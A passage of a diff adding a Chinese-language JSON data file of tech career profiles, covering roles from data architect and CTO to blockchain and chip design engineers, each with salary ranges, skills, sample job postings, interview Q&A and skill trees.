+        "a": "1.现状评估(IT基础设施/业务流程/数据资产)；2.制定路线图(云迁移→数据中台→AI应用)；3.分阶段实施(IaaS→PaaS→SaaS)；4.ROI分析与风险管控。",
+        "link": ""
+      },
+      {
+        "category": "沟通",
+        "difficulty": "easy",
+        "q": "如何向非技术背景的CEO解释微服务架构的价值？",
+        "a": "用类比：传统单体像一栋大楼(改一处影响整体)，微服务像乐高积木(独立替换/组合)。价值：更快交付新功能、局部故障不影响全局、技术团队可独立工作。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "技术广度",
+        "type": "core",
+        "children": [
+          {
+            "name": "云计算(AWS/Azure)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "AI/ML基础",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "大数据与IoT",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "行业知识",
+        "type": "core",
+        "children": [
+          {
+            "name": "金融/制造/零售",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "数字化转型方法论",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "软技能",
+        "type": "core",
+        "children": [
+          {
+            "name": "方案编写与演示",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "客户沟通与需求分析",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "dataarchitect",
+    "icon": "📐",
+    "title": "数据架构师",
+    "desc": "设计企业数据模型与治理体系，构建数据中台",
+    "salary": "30k-55k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "数据建模(ER/维度)",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "数据仓库/数据湖",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "ETL/ELT管道",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "数据治理(DAMA)",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "大数据平台(Hadoop/Spark)",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "数据库基础",
+      "数据仓库理论",
+      "大数据技术",
+      "数据治理",
+      "数据中台实践"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "数据架构师",
+        "salary": "35k-65k·16薪",
+        "tags": [
+          "数据建模",
+          "数据中台",
+          "大数据平台",
+          "8年以上"
+        ],
+        "desc": "负责淘宝/天猫数据中台架构设计与数据治理"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "字节跳动",
+        "position": "大数据架构师",
+        "salary": "40k-70k·15薪",
+        "tags": [
+          "PB级数据",
+          "实时数仓",
+          "指标体系",
+          "Flink/Hive"
+        ],
+        "desc": "负责抖音数据平台架构设计与技术演进"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "建模",
+        "difficulty": "medium",
+        "q": "星型模型和雪花模型各有什么优缺点？",
+        "a": "星型：事实表直接关联维度表、查询效率高、冗余多；雪花：维度表进一步规范化、节省存储、查询需多Join。现代数仓多采用星型+宽表。",
+        "link": ""
+      },
+      {
+        "category": "治理",
+        "difficulty": "medium",
+        "q": "如何设计一个企业的数据治理体系？",
+        "a": "1.组织架构(数据管理委员会)；2.标准规范(命名/建模/安全)；3.平台工具(元数据/数据质量/血缘)；4.流程机制(变更审批/问题追踪)。参考DAMA框架。",
+        "link": "https://www.dama.org/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "数据建模",
+        "type": "core",
+        "children": [
+          {
+            "name": "ER建模与维度建模",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "数据仓库设计",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "大数据平台",
+        "type": "core",
+        "children": [
+          {
+            "name": "Hadoop/Spark/Hive",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Flink/Kafka",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "数据治理",
+        "type": "core",
+        "children": [
+          {
+            "name": "DAMA体系",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "数据质量与血缘",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "cto",
+    "icon": "👑",
+    "title": "技术总监/CTO",
+    "desc": "技术管理与战略，带领技术团队实现业务目标",
+    "salary": "40k-100k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "技术战略规划",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "团队管理",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "架构设计",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "业务理解",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "技术债治理",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "技术深度积累",
+      "团队管理",
+      "业务与财务",
+      "战略规划"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "某独角兽",
+        "position": "CTO/技术VP",
+        "salary": "80k-150k·期权",
+        "tags": [
+          "10年以上",
+          "团队管理",
+          "技术战略",
+          "创业经验"
+        ],
+        "desc": "全面负责公司技术战略与团队建设"
+      },
+      {
+        "category": "soft",
+        "highlight": true,
+        "company": "某上市公司",
+        "position": "技术总监",
+        "salary": "50k-80k·16薪",
+        "tags": [
+          "技术规划",
+          "跨部门协作",
+          "预算管理",
+          "团队50+"
+        ],
+        "desc": "负责技术部门管理与技术方向决策"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "管理",
+        "difficulty": "medium",
+        "q": "如何平衡技术债务和业务需求？",
+        "a": "1.建立技术债台账；2.每次迭代固定20-30%时间还技术债；3.业务需求优先但有底线；4.大重构需证明ROI并与业务方协商排期。",
+        "link": ""
+      },
+      {
+        "category": "战略",
+        "difficulty": "hard",
+        "q": "技术团队从20人扩展到100人面临哪些挑战？",
+        "a": "1.组织结构(按业务线还是技术栈)；2.沟通效率指数增长；3.技术一致性(架构委员会)；4.人才梯队(内部培养+外部引进)；5.文化稀释(Onboarding/技术分享)。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "技术能力",
+        "type": "core",
+        "children": [
+          {
+            "name": "架构设计",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "技术广度",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "管理能力",
+        "type": "core",
+        "children": [
+          {
+            "name": "团队建设",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "项目管理",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "绩效与激励",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "商业能力",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "商业模式分析",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "技术成本优化",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "techwriter",
+    "icon": "📝",
+    "title": "技术文档工程师",
+    "desc": "编写API文档与技术写作，让复杂技术变得易懂",
+    "salary": "15k-30k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "技术写作",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "API文档(Swagger)",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Markdown/Doc工具",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "翻译/本地化",
+        "importance": 3,
+        "courseId": null
+      },
+      {
+        "name": "基础编程理解",
+        "importance": 3,
+        "courseId": "clang"
+      }
+    ],
+    "learningPath": [
+      "写作基础",
+      "技术理解",
+      "文档工具",
+      "国际化写作"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "技术文档工程师",
+        "salary": "18k-35k·15薪",
+        "tags": [
+          "API写作",
+          "英文流利",
+          "开源文档",
+          "3年以上"
+        ],
+        "desc": "负责开放平台API文档和技术博客编写"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "微软/Google",
+        "position": "Technical Writer",
+        "salary": "25k-50k·14薪",
+        "tags": [
+          "英语母语级",
+          "SaaS文档",
+          "信息架构",
+          "UX写作"
+        ],
+        "desc": "负责云服务产品文档体系建设和维护"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "写作",
+        "difficulty": "easy",
+        "q": "好的API文档应该包含哪些要素？",
+        "a": "1.概述(是什么/解决什么问题)；2.快速开始(5分钟上手)；3.API参考(端点/参数/响应/错误码)；4.代码示例多语言；5.常见问题FAQ；6.变更日志。",
+        "link": ""
+      },
+      {
+        "category": "工具",
+        "difficulty": "easy",
+        "q": "Markdown和reStructuredText各自适用场景？",
+        "a": "Markdown：简洁、GitHub通用，适合README/博客；reStructuredText：功能更强(交叉引用/表格)，Sphinx文档系统专用。软件行业Markdown为主流。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "写作能力",
+        "type": "core",
+        "children": [
+          {
+            "name": "技术写作规范",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "API文档",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "信息架构",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "技术背景",
+        "type": "core",
+        "children": [
+          {
+            "name": "编程基础",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "API/SDK理解",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "工具",
+        "type": "core",
+        "children": [
+          {
+            "name": "Markdown/Docusaurus",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "Swagger/OpenAPI",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "techconsultant",
+    "icon": "💼",
+    "title": "技术咨询顾问",
+    "desc": "为客户提供数字化转型咨询与技术方案建议",
+    "salary": "20k-45k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "技术方案设计",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "行业分析",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "PPT/演示能力",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "项目管理",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "云计算/AI",
+        "importance": 3,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "技术广度",
+      "行业深耕",
+      "咨询方法论",
+      "项目管理"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "埃森哲/德勤",
+        "position": "技术咨询顾问",
+        "salary": "20k-40k·14薪",
+        "tags": [
+          "数字化咨询",
+          "方案设计",
+          "行业经验",
+          "PMP加分"
+        ],
+        "desc": "负责企业数字化转型项目交付"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "IBM",
+        "position": "IT咨询顾问",
+        "salary": "25k-50k·13薪",
+        "tags": [
+          "混合云",
+          "IT战略",
+          "英文流利",
+          "MBA加分"
+        ],
+        "desc": "负责大中型企业IT战略咨询"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "咨询",
+        "difficulty": "medium",
+        "q": "如何评估一个企业是否适合上云？",
+        "a": "6维度评估：1.业务需求(弹性/全球化)；2.技术架构(耦合度)；3.合规要求(数据主权)；4.成本分析(TCO对比)；5.团队能力；6.迁移复杂度。输出评估报告和迁移路线图。",
+        "link": ""
+      },
+      {
+        "category": "方案",
+        "difficulty": "medium",
+        "q": "客户说方案太贵，你怎么回应？",
+        "a": "1.ROI量化(成本节省/效率提升)；2.最小可行方案分阶段投入；3.对比不投入的风险(竞品/技术债)；4.行业对标。永远用数据和业务价值说话。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "咨询方法论",
+        "type": "core",
+        "children": [
+          {
+            "name": "结构化思维",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "方案设计与交付",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "ROI分析与价值量化",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "技术广度",
+        "type": "core",
+        "children": [
+          {
+            "name": "云计算",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "AI/大数据",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "行业知识",
+        "type": "core",
+        "children": [
+          {
+            "name": "金融/制造/零售",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "数字化转型",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "projectmanager",
+    "icon": "📊",
+    "title": "项目经理",
+    "desc": "负责项目进度与风险管理，确保项目按时交付",
+    "salary": "18k-40k",
+    "demand": "高",
+    "skills": [
+      {
+        "name": "PMP/敏捷方法论",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "进度与风险管理",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "跨部门沟通",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Jira/MS Project",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "技术理解力",
+        "importance": 3,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "项目管理基础",
+      "敏捷实践",
+      "技术理解",
+      "干系人管理",
+      "数据驱动管理"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "技术项目经理",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "PMP/ACP",
+          "敏捷",
+          "技术背景",
+          "跨团队协作"
+        ],
+        "desc": "负责抖音/TikTok核心项目交付与资源协调"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "PMO项目经理",
+        "salary": "20k-40k·16薪",
+        "tags": [
+          "项目管理",
+          "流程优化",
+          "OKR",
+          "PMP必须"
+        ],
+        "desc": "负责微信事业群项目群管理"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "管理",
+        "difficulty": "medium",
+        "q": "项目延期了怎么处理？",
+        "a": "1.分析根因(资源/需求变化/技术问题)；2.透明沟通(不隐瞒)；3.方案：赶工/快速跟进/砍范围(MVP)/延期协商；4.预防措施(增加缓冲/更早风险识别)。",
+        "link": ""
+      },
+      {
+        "category": "敏捷",
+        "difficulty": "easy",
+        "q": "Scrum中Product Owner和Scrum Master的职责区别？",
+        "a": "PO：对产品价值负责、管理Backlog优先级、定义验收标准；SM：对流程负责、移除障碍、引导Scrum仪式、教练团队。PO关注「做什么」，SM关注「怎么做更好」。",
+        "link": "https://scrumguides.org/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "项目管理",
+        "type": "core",
+        "children": [
+          {
+            "name": "PMP/PMBOK",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "敏捷(Scrum/Kanban)",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "风险管理",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "工具",
+        "type": "core",
+        "children": [
+          {
+            "name": "Jira/Confluence",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "MS Project/甘特图",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "软技能",
+        "type": "core",
+        "children": [
+          {
+            "name": "干系人管理",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "沟通与演示",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "autonomous",
+    "icon": "🚗",
+    "title": "自动驾驶工程师",
+    "desc": "研发自动驾驶感知/规划/控制系统",
+    "salary": "30k-70k",
+    "demand": "高",
+    "skills": [
+      {
+        "name": "C++/Python",
+        "importance": 5,
+        "courseId": "clang"
+      },
+      {
+        "name": "ROS/中间件",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "计算机视觉/SLAM",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "路径规划/控制",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "传感器融合",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "编程基础",
+      "感知技术",
+      "定位与建图",
+      "规划控制",
+      "系统集成"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "百度Apollo",
+        "position": "自动驾驶感知算法工程师",
+        "salary": "35k-70k·16薪",
+        "tags": [
+          "C++",
+          "深度学习",
+          "3D检测",
+          "顶会论文"
+        ],
+        "desc": "负责L4级自动驾驶感知算法研发与落地"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "蔚来/小鹏",
+        "position": "自动驾驶规划工程师",
+        "salary": "35k-65k·15薪",
+        "tags": [
+          "C++",
+          "路径规划",
+          "轨迹优化",
+          "实车经验"
+        ],
+        "desc": "负责量产车自动驾驶规划控制模块开发"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "感知",
+        "difficulty": "hard",
+        "q": "BEV(Bird Eye View)感知的优势是什么？",
+        "a": "1.统一表征(融合多传感器到同一坐标)；2.时序融合更自然；3.直接输出可行驶区域给规划模块；4.解决透视失真。代表工作：BEVFormer/BEVDet。",
+        "link": ""
+      },
+      {
+        "category": "规划",
+        "difficulty": "medium",
+        "q": "A*算法在自动驾驶路径规划中的应用？",
+        "a": "A*在结构化道路上生成参考路径，考虑障碍物(代价地图)、交通规则(红绿灯)、舒适度(曲率约束)。Hybrid A*考虑车辆运动学约束，更适合泊车场景。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "感知",
+        "type": "core",
+        "children": [
+          {
+            "name": "计算机视觉/3D检测",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "传感器融合",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "深度学习框架",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "定位建图",
+        "type": "core",
+        "children": [
+          {
+            "name": "SLAM(LiDAR/视觉)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "高精地图",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "规划控制",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "路径规划(A*/Lattice)",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "PID/MPC控制",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "iot",
+    "icon": "📡",
+    "title": "物联网工程师",
+    "desc": "开发智能硬件与IoT平台，连接物理世界",
+    "salary": "20k-45k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "嵌入式C/C++",
+        "importance": 5,
+        "courseId": "clang"
+      },
+      {
+        "name": "MQTT/CoAP协议",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "IoT云平台(AWS IoT)",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "传感器/硬件接口",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "边缘计算",
+        "importance": 3,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "嵌入式基础",
+      "通信协议",
+      "IoT云平台",
+      "边缘计算",
+      "IoT安全"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "小米",
+        "position": "IoT平台工程师",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "MQTT",
+          "嵌入式",
+          "云平台",
+          "智能家居"
+        ],
+        "desc": "负责小米IoT平台设备接入与管理"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "华为",
+        "position": "物联网解决方案工程师",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "NB-IoT",
+          "边缘计算",
+          "工业物联网",
+          "C/C++"
+        ],
+        "desc": "负责华为工业物联网解决方案开发"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "协议",
+        "difficulty": "medium",
+        "q": "MQTT和HTTP在IoT场景的优劣对比？",
+        "a": "MQTT：发布订阅模式、QoS三级、保持长连接、二进制协议(轻量)、适合低功耗设备；HTTP：请求响应模式、每次新建连接、文本协议(开销大)、更适合偶尔上报场景。",
+        "link": "https://mqtt.org/"
+      },
+      {
+        "category": "设备",
+        "difficulty": "medium",
+        "q": "IoT设备OTA升级的安全设计？",
+        "a": "1.固件签名验证(RSA/ECDSA)；2.安全启动链(Boot→App)；3.差分升级减少流量；4.回滚保护(Anti-rollback)；5.升级通道加密(TLS)；6.断点续传。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "嵌入式",
+        "type": "core",
+        "children": [
+          {
+            "name": "MCU/RTOS",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "传感器驱动",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "通信协议",
+        "type": "core",
+        "children": [
+          {
+            "name": "MQTT/CoAP",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "WiFi/BLE/LoRa",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "云平台",
+        "type": "core",
+        "children": [
+          {
+            "name": "AWS IoT/Azure IoT",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "边缘计算",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "robotics",
+    "icon": "🤖",
+    "title": "机器人软件工程师",
+    "desc": "开发ROS机器人操作系统与运动控制算法",
+    "salary": "25k-55k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "ROS/ROS2",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "C++/Python",
+        "importance": 5,
+        "courseId": "clang"
+      },
+      {
+        "name": "运动规划与控制",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "计算机视觉",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "SLAM",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "编程与ROS基础",
+      "运动规划",
+      "感知与定位",
+      "控制算法",
+      "系统集成"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "大疆",
+        "position": "机器人软件工程师",
+        "salary": "30k-60k·16薪",
+        "tags": [
+          "ROS",
+          "C++",
+          "SLAM",
+          "运动控制"
+        ],
+        "desc": "负责无人机/机器人软件架构与导航算法开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "优必选",
+        "position": "人形机器算法工程师",
+        "salary": "25k-50k·14薪",
+        "tags": [
+          "运动规划",
+          "平衡控制",
+          "IMU",
+          "ROS2"
+        ],
+        "desc": "负责人形机器人运动控制算法"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "ROS",
+        "difficulty": "medium",
+        "q": "ROS1和ROS2的核心区别？",
+        "a": "ROS1：基于Master节点、TCP/UDP通信、仅Linux；ROS2：去中心化DDS通信、支持Windows/Mac、实时性改进(QoS策略)、支持多机器人、安全增强。ROS2更适合工业和产品化场景。",
+        "link": "https://docs.ros.org/en/rolling/"
+      },
+      {
+        "category": "规划",
+        "difficulty": "hard",
+        "q": "MoveIt的碰撞检测和路径规划流程？",
+        "a": "1.运动学求解(IK/FK)；2.碰撞检测(FCL/Bullet)；3.路径规划(OMPL/RRT*/PRM)→生成关节空间轨迹；4.轨迹后处理(时间参数化/平滑)。核心：在关节空间中找无碰撞路径。",
+        "link": "https://moveit.ros.org/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "ROS",
+        "type": "core",
+        "children": [
+          {
+            "name": "ROS1/ROS2核心",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "MoveIt运动规划",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Gazebo仿真",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "算法",
+        "type": "core",
+        "children": [
+          {
+            "name": "SLAM定位建图",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "视觉感知",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "控制",
+        "type": "core",
+        "children": [
+          {
+            "name": "PID/力控",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "运动学求解",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "blockchain",
+    "icon": "⛓️",
+    "title": "区块链开发工程师",
+    "desc": "开发区块链智能合约与DApp去中心化应用",
+    "salary": "25k-55k",
+    "demand": "中",
+    "skills": [
+      {
+        "name": "Solidity/Rust",
+        "importance": 5,
+        "courseId": "clang"
+      },
+      {
+        "name": "智能合约开发",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Ethereum/EVM",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Web3.js/Ethers.js",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "密码学/共识机制",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "区块链基础",
+      "智能合约开发",
+      "DApp全栈",
+      "合约安全审计",
+      "Layer2与跨链"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "币安/OKX",
+        "position": "区块链开发工程师",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "Solidity",
+          "EVM",
+          "合约审计",
+          "DeFi经验"
+        ],
+        "desc": "负责交易所链上产品与DeFi协议开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "蚂蚁链",
+        "position": "区块链开发(联盟链)",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "Go/Rust",
+          "共识算法",
+          "企业级BaaS",
+          "安全"
+        ],
+        "desc": "负责蚂蚁链底层协议与企业BaaS平台"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "合约",
+        "difficulty": "medium",
+        "q": "Solidity中重入攻击的原理和防护？",
+        "a": "攻击者合约在fallback/receive中递归调用目标合约的提款函数，在余额更新前多次提款。防护：1.先更新状态再转移ETH(Check-Effects-Interactions)；2.使用ReentrancyGuard；3.使用transfer/send(2300 gas限制)替代call。",
+        "link": "https://docs.soliditylang.org/en/latest/security-considerations.html"
+      },
+      {
+        "category": "Layer2",
+        "difficulty": "hard",
+        "q": "Optimistic Rollup和ZK Rollup的区别？",
+        "a": "Optimistic：假设交易有效→欺诈证明挑战期(7天)→提款慢；ZK：有效性证明→即时最终性→提款快但证明生成成本高。ZK更适合支付，Optimistic更适合DeFi(生态更成熟)。",
+        "link": "https://ethereum.org/en/developers/docs/scaling/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "合约开发",
+        "type": "core",
+        "children": [
+          {
+            "name": "Solidity",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "ERC标准",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "合约安全",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "DApp全栈",
+        "type": "core",
+        "children": [
+          {
+            "name": "Web3.js/Ethers.js",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Hardhat/Truffle",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "进阶",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "Layer2/Rollup",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "Rust(Solana/Near)",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "chipdesign",
+    "icon": "💎",
+    "title": "芯片设计工程师",
+    "desc": "使用Verilog/VHDL进行数字IC设计与验证",
+    "salary": "25k-60k",
+    "demand": "高",
+    "skills": [
+      {
+        "name": "Verilog/VHDL",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "数字电路设计",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "SystemVerilog/UVM",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "FPGA原型验证",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "EDA工具(VCS/DC)",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "数字电路基础",
+      "HDL语言",
+      "EDA工具",
+      "验证方法学",
+      "架构设计"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "华为海思",
+        "position": "数字IC设计工程师",
+        "salary": "30k-60k·16薪",
+        "tags": [
+          "Verilog",
+          "SoC设计",
+          "STA",
+          "硕士以上"
+        ],
+        "desc": "负责麒麟/昇腾等芯片的SoC模块设计与验证"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "紫光展锐",
+        "position": "芯片前端设计工程师",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "RTL设计",
+          "综合",
+          "功耗优化",
+          "DFT"
+        ],
+        "desc": "负责5G基带芯片前端设计"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "设计",
